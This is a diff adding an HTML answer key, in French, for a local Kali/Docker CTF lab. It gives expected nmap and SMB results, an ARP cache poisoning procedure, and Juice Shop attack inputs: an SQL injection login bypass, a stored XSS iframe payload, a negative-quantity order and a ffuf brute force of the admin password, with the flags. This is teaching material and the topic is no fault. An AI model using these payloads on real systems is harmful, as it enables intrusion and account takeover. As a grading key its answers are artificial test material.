@@ -1,0 +1,465 @@
+<!doctype html>
+<html lang="fr">
+<head>
+  <meta charset="utf-8">
+  <title>CTF — Corrigé</title>
+  <style>
+@page {
+  size: A4;
+  margin: 18mm 16mm 18mm 16mm;
+}
+
+* { box-sizing: border-box; }
+
+body {
+  margin: 0;
+  color: #37352f;
+  font-family: Arial, Helvetica, sans-serif;
+  font-size: 12pt;
+  line-height: 1.55;
+}
+
+.page {
+  max-width: 760px;
+  margin: 0 auto;
+}
+
+h1 {
+  margin: 0 0 12px;
+  font-size: 25.5pt;
+  line-height: 1.15;
+  letter-spacing: -0.02em;
+}
+
+h2 {
+  margin: 30px 0 8px;
+  padding-top: 14px;
+  border-top: 1px solid #dededb;
+  font-size: 18pt;
+  line-height: 1.25;
+  break-after: avoid;
+}
+
+h3 {
+  margin: 22px 0 6px;
+  font-size: 14pt;
+  line-height: 1.3;
+  break-after: avoid;
+}
+
+h4 {
+  margin: 18px 0 5px;
+  font-size: 11.5pt;
+  break-after: avoid;
+}
+
+p { margin: 7px 0; }
+
+ul, ol {
+  margin: 8px 0 10px;
+  padding-left: 26px;
+}
+
+li { margin: 4px 0; }
+
+code {
+  font-family: "DejaVu Sans Mono", "Courier New", monospace;
+  font-size: 0.86em;
+  background: #f5f4f1;
+  border: 1px solid #e5e5e2;
+  border-radius: 4px;
+  padding: 1px 4px;
+  white-space: normal;
+  overflow-wrap: anywhere;
+}
+
+pre {
+  margin: 10px 0 14px;
+  padding: 11px 13px;
+  background: #f5f4f1;
+  border: 1px solid #dededb;
+  border-radius: 7px;
+  overflow: hidden;
+  break-inside: avoid;
+}
+
+pre code {
+  display: block;
+  padding: 0;
+  border: 0;
+  background: transparent;
+  white-space: pre-wrap;
+  overflow-wrap: anywhere;
+  font-size: 8.7pt;
+  line-height: 1.45;
+}
+
+table {
+  width: 100%;
+  margin: 12px 0 16px;
+  border-collapse: collapse;
+  font-size: 10pt;
+  break-inside: avoid;
+}
+
+th, td {
+  border: 1px solid #dededb;
+  padding: 7px 8px;
+  text-align: left;
+  vertical-align: top;
+}
+
+thead th {
+  background: #f5f4f1;
+  font-weight: 700;
+}
+
+tbody tr:nth-child(even) {
+  background: #fcfcfb;
+}
+
+hr {
+  margin: 26px 0;
+  border: 0;
+  border-top: 1px solid #dededb;
+}
+
+.tag {
+  display: inline-block;
+  margin-bottom: 12px;
+  padding: 2px 9px;
+  border-radius: 5px;
+  background: #fbecea;
+  color: #b4584e;
+  font-size: 9pt;
+  font-weight: 700;
+}
+
+.tag.corrige {
+  background: #e9f6ee;
+  color: #2f8f5b;
+}
+
+.lede {
+  margin: 0 0 16px;
+  color: #787774;
+  font-size: 12.75pt;
+}
+
+.callout {
+  margin: 13px 0;
+  padding: 10px 13px;
+  border-left: 4px solid #4a4a4a;
+  border-radius: 0 7px 7px 0;
+  background: #f7f7f5;
+  break-inside: avoid;
+}
+
+.callout.warn {
+  border-color: #c9881f;
+  background: #fbf6ea;
+}
+
+.callout.info {
+  border-color: #3f6ea5;
+  background: #eef4fb;
+}
+
+.callout.ok {
+  border-color: #2f8f5b;
+  background: #f0f8f3;
+}
+
+.callout strong {
+  display: block;
+  margin-bottom: 3px;
+  font-size: 9pt;
+  text-transform: uppercase;
+  letter-spacing: 0.04em;
+}
+
+.footer {
+  margin-top: 35px;
+  padding-top: 12px;
+  border-top: 1px solid #dededb;
+  color: #787774;
+  font-size: 9pt;
+}
+
+a { color: #3b6db5; text-decoration: none; }
+</style>
+</head>
+<body>
+  <main class="page">
+    <span class="tag corrige">CORRIGÉ</span>
+    <h1>CTF — Corrigé du sujet</h1>
+<p>Ce corrigé donne les résultats attendus, les preuves de validation et les explications à fournir. Les réponses doivent rester limitées au laboratoire.</p>
+<hr />
+<h1>Phase 1 — Reconnaissance et énumération réseau</h1>
+<h2>Résultat attendu pour <code>nmap -sn</code></h2>
+<p>Le sous-réseau réel doit être lu dans <code>.env</code> ou dans Docker.</p>
+<p>Sur la DMZ, Nmap doit trouver :</p>
+<ul>
+<li><code>172.23.0.1</code> : passerelle Docker / interface de Kali ;</li>
+<li><code>172.23.0.10</code> : hôte factice ;</li>
+<li><code>172.23.0.11</code> : hôte factice ;</li>
+<li><code>172.23.0.13</code> : Redis ;</li>
+<li><code>172.23.0.14</code> : hôte factice.</li>
+</ul>
+<p>Sur le LAN, Nmap doit trouver :</p>
+<ul>
+<li><code>172.24.0.1</code> : passerelle Docker / interface de Kali ;</li>
+<li><code>172.24.0.12</code> : MySQL ;</li>
+<li><code>172.24.0.13</code> : Samba ;</li>
+<li><code>172.24.0.14</code> : SNMP.</li>
+</ul>
+<p>Les adresses <code>.1</code> sont les passerelles de Kali vers les bridges Docker. Elles ne représentent pas des serveurs supplémentaires de l'application.</p>
+<h2>Résultat attendu pour les scans de ports</h2>
+<table>
+<thead>
+<tr>
+<th>Adresse</th>
+<th>Port / protocole</th>
+<th>Service</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td><code>172.23.0.13</code></td>
+<td><code>6379/TCP</code></td>
+<td>Redis</td>
+</tr>
+<tr>
+<td><code>172.24.0.12</code></td>
+<td><code>3306/TCP</code></td>
+<td>MySQL</td>
+</tr>
+<tr>
+<td><code>172.24.0.13</code></td>
+<td><code>445/TCP</code></td>
+<td>Samba</td>
+</tr>
+<tr>
+<td><code>172.24.0.14</code></td>
+<td><code>161/UDP</code></td>
+<td>SNMP</td>
+</tr>
+</tbody>
+</table>
+<p>Un scan <code>-sV</code> ne prouve pas que tous les ports ont été testés. Il utilise une sélection de ports. Une cible vivante peut donc apparaître sans port ouvert dans ce résultat.</p>
+<h2>SMB — sortie attendue</h2>
+<p>La commande :</p>
+<pre><code class="language-sh">smbclient -L //172.24.0.13 -U '%' -N
+</code></pre>
+<p>doit montrer au moins :</p>
+<pre><code class="language-text">public
+staff
+</code></pre>
+<p>La commande de téléchargement :</p>
+<pre><code class="language-sh">smbclient //172.24.0.13/public -U '%' -N -c 'ls; get policy.txt -'
+</code></pre>
+<p>doit afficher le contenu :</p>
+<pre><code class="language-text">Politique de securite - environnement de formation uniquement
+
+Flag: CTF{public_share_policy_demo}
+
+Ce document et ce flag sont fictifs...
+</code></pre>
+<h2>Validation du Flag 1</h2>
+<p>La preuve minimale est :</p>
+<pre><code class="language-text">CTF{public_share_policy_demo}
+</code></pre>
+<p>L'étudiant doit aussi expliquer que :</p>
+<ul>
+<li><code>-N</code> signifie absence de mot de passe ;</li>
+<li><code>%</code> représente un nom d'utilisateur vide ;</li>
+<li><code>public</code> autorise l'accès invité ;</li>
+<li><code>staff</code> est protégé par authentification.</li>
+</ul>
+<hr />
+<h1>Phase 2 — Task 1 ARP cache poisoning</h1>
+<h2>Principe du paquet forgé</h2>
+<p>Host A doit recevoir une réponse ARP indiquant :</p>
+<pre><code class="language-text">10.99.0.6 -&gt; MAC de Host M
+</code></pre>
+<p>Le paquet doit donc avoir :</p>
+<ul>
+<li><code>ARP.op = 2</code> : réponse ARP ;</li>
+<li><code>ARP.psrc = 10.99.0.6</code> : adresse IP prétendument possédée par Host B ;</li>
+<li><code>ARP.hwsrc = MAC_HOST_M</code> : adresse MAC réellement utilisée par Host M ;</li>
+<li><code>ARP.pdst = 10.99.0.5</code> : adresse IP de Host A ;</li>
+<li><code>ARP.hwdst = MAC_HOST_A</code> : adresse MAC de Host A ;</li>
+<li>Ethernet <code>src = MAC_HOST_M</code> ;</li>
+<li>Ethernet <code>dst = MAC_HOST_A</code>.</li>
+</ul>
+<p>La phase doit être réalisée dans les conteneurs :</p>
+<pre><code class="language-sh">docker exec -ti secu-host-m-1 /bin/sh
+docker exec -ti secu-host-a-1 /bin/sh
+</code></pre>
+<p>Le script est lancé depuis le shell de Host M :</p>
+<pre><code class="language-sh">python3 /app/arp_poison.py \
+  --interface eth0 \
+  --target-ip 10.99.0.5 \
+  --spoof-ip 10.99.0.6 \
+  --count 5
+</code></pre>
+<p>La vérification est faite depuis le shell de Host A avec :</p>
+<pre><code class="language-sh">arp -n
+</code></pre>
+<h2>Résultat attendu dans Host A</h2>
+<p>Avant l'attaque :</p>
+<pre><code class="language-text">10.99.0.6 ether &lt;MAC_REELLE_HOST_B&gt; C eth0
+</code></pre>
+<p>Après l'attaque :</p>
+<pre><code class="language-text">10.99.0.6 ether &lt;MAC_HOST_M&gt; C eth0
+</code></pre>
+<p>La MAC de Host M est obtenue avec :</p>
+<pre><code class="language-sh">cat /sys/class/net/eth0/address
+</code></pre>
+<h2>Validation du Flag 2</h2>
+<p>Le Flag est construit avec la MAC observée :</p>
+<pre><code class="language-text">CTF{ARP_10.99.0.6_&lt;MAC_HOST_M&gt;}
+</code></pre>
+<p>Exemple :</p>
+<pre><code class="language-text">CTF{ARP_10.99.0.6_02:42:0a:09:00:69}
+</code></pre>
+<p>La validation exige que :</p>
+<ol>
+<li>la MAC de Host M soit identique à celle affichée pour <code>10.99.0.6</code> dans Host A ;</li>
+<li>les sorties avant/après soient fournies ;</li>
+<li>l'étudiant explique pourquoi <code>psrc</code> et <code>hwsrc</code> sont différents :
+   - <code>psrc</code> est l'adresse IP usurpée ;
+   - <code>hwsrc</code> est la MAC réelle de l'attaquant.</li>
+</ol>
+<hr />
+<h1>Phase 3 — OWASP Juice Shop</h1>
+<h2>3a — SQL injection d'authentification</h2>
+<h3>Requête normale</h3>
+<pre><code class="language-http">POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3001
+Content-Type: application/json
+
+{&quot;email&quot;:&quot;test@example.com&quot;,&quot;password&quot;:&quot;Test123!&quot;}
+</code></pre>
+<h3>Requête injectée</h3>
+<pre><code class="language-http">POST /rest/user/login HTTP/1.1
+Host: 127.0.0.1:3001
+Content-Type: application/json
+
+{&quot;email&quot;:&quot;admin' --&quot;,&quot;password&quot;:&quot;x&quot;}
+</code></pre>
+<p>Le payload exact est :</p>
+<pre><code class="language-text">admin' --
+</code></pre>
+<h3>Explication</h3>
+<p>La requête SQL devient conceptuellement :</p>
+<pre><code class="language-sql">WHERE email = 'admin' --' AND password = 'x'
+</code></pre>
+<p>La partie <code>--</code> démarre un commentaire SQL. La vérification du mot de passe est donc neutralisée.</p>
+<h3>Résultat attendu</h3>
+<ul>
+<li>réponse <code>HTTP 200</code> ;</li>
+<li>jeton JWT administrateur ;</li>
+<li>challenge <code>Login Admin</code> résolu ;</li>
+<li>absence de mot de passe administrateur valide.</li>
+</ul>
+<h2>3b — XSS stockée</h2>
+<h3>Payload exact</h3>
+<pre><code class="language-text">&lt;iframe src=&quot;javascript:alert(`xss`)&quot;&gt;
+</code></pre>
+<p>Dans le JSON, les guillemets sont échappés :</p>
+<pre><code class="language-json">&quot;email&quot;:&quot;&lt;iframe src=\&quot;javascript:alert(`xss`)\&quot;&gt;&quot;
+</code></pre>
+<h3>Résultat attendu</h3>
+<p>La requête :</p>
+<pre><code class="language-http">POST /api/Users
+</code></pre>
+<p>doit recevoir une réponse <code>HTTP 201</code>.</p>
+<p>Puis, après connexion en administrateur et ouverture de :</p>
+<pre><code class="language-text">http://127.0.0.1:3001/#/administration
+</code></pre>
+<p>le navigateur doit afficher une boîte contenant :</p>
+<pre><code class="language-text">xss
+</code></pre>
+<h3>Explication</h3>
+<p>Le contenu est :</p>
+<ol>
+<li>fourni par l'utilisateur ;</li>
+<li>enregistré par le serveur ;</li>
+<li>affiché dans la page d'administration ;</li>
+<li>interprété comme HTML/JavaScript par le navigateur de l'administrateur.</li>
+</ol>
+<p>Le contenu est donc stocké et déclenché dans le navigateur d'un autre utilisateur.</p>
+<h2>3c — Quantité négative</h2>
+<h3>Requête normale</h3>
+<pre><code class="language-json">{&quot;ProductId&quot;:&lt;PRODUCT_ID&gt;,&quot;BasketId&quot;:&lt;BASKET_ID&gt;,&quot;quantity&quot;:1}
+</code></pre>
+<h3>Requête modifiée</h3>
+<pre><code class="language-json">{&quot;ProductId&quot;:&lt;PRODUCT_ID&gt;,&quot;BasketId&quot;:&lt;BASKET_ID&gt;,&quot;quantity&quot;:-100}
+</code></pre>
+<h3>Résultat attendu</h3>
+<ul>
+<li>réponse HTTP de l'API acceptant la requête ;</li>
+<li>total de commande négatif ;</li>
+<li>challenge <code>Payback Time</code> résolu.</li>
+</ul>
+<h3>Explication</h3>
+<p>L'interface empêche une quantité négative, mais l'API accepte la valeur. Le serveur ne vérifie pas la règle métier :</p>
+<pre><code class="language-text">quantité &gt; 0
+total &gt;= 0
+</code></pre>
+<p>Un type numérique valide ne suffit pas : <code>-100</code> est bien un nombre, mais une quantité négative n'a pas de sens métier.</p>
+<h2>3d — Force brute ffuf</h2>
+<h3>Commande attendue</h3>
+<pre><code class="language-sh">ffuf -w /usr/share/wordlists/rockyou.txt \
+  -X POST \
+  -u http://127.0.0.1:3001/rest/user/login \
+  -H 'Content-Type: application/json' \
+  -d '{&quot;email&quot;:&quot;admin@juice-sh.op&quot;,&quot;password&quot;:&quot;FUZZ&quot;}' \
+  -mc 200 \
+  -fr 'Invalid email or password'
+</code></pre>
+<h3>Résultat attendu</h3>
+<p>La réponse <code>HTTP 200</code> correspondant au mot de passe doit afficher :</p>
+<pre><code class="language-text">admin123
+</code></pre>
+<p>La réponse JSON doit contenir un jeton d'authentification.</p>
+<h3>Explication</h3>
+<p><code>FUZZ</code> est remplacé par chaque mot de passe de <code>rockyou.txt</code>.</p>
+<p>Le filtre :</p>
+<pre><code class="language-text">-mc 200
+</code></pre>
+<p>conserve les réponses HTTP 200.</p>
+<p>Le filtre :</p>
+<pre><code class="language-text">-fr 'Invalid email or password'
+</code></pre>
+<p>exclut les réponses d'échec.</p>
+<hr />
+<h1>Critères de remise</h1>
+<p>Pour chaque phase, l'étudiant doit remettre :</p>
+<ol>
+<li>les commandes exécutées ;</li>
+<li>les sorties utiles ;</li>
+<li>les requêtes Burp modifiées ;</li>
+<li>les réponses HTTP ;</li>
+<li>les flags ;</li>
+<li>une explication courte du mécanisme.</li>
+</ol>
+<p>Une capture seule ne suffit pas. Chaque preuve doit être reliée à une commande ou à une requête précise.</p>
+<hr />
+<h1>Arrêt du laboratoire</h1>
+<pre><code class="language-sh">docker compose \
+  -f docker-compose.yml \
+  -f docker-compose.ctf.yml \
+  down
+</code></pre>
+<p>Pour supprimer aussi les données MySQL :</p>
+<pre><code class="language-sh">docker compose \
+  -f docker-compose.yml \
+  -f docker-compose.ctf.yml \
+  down -v
+</code></pre>
+    <div class="footer">Document généré pour le laboratoire CTF local — Kali Linux / Docker.</div>
+  </main>
+</body>
+</html>
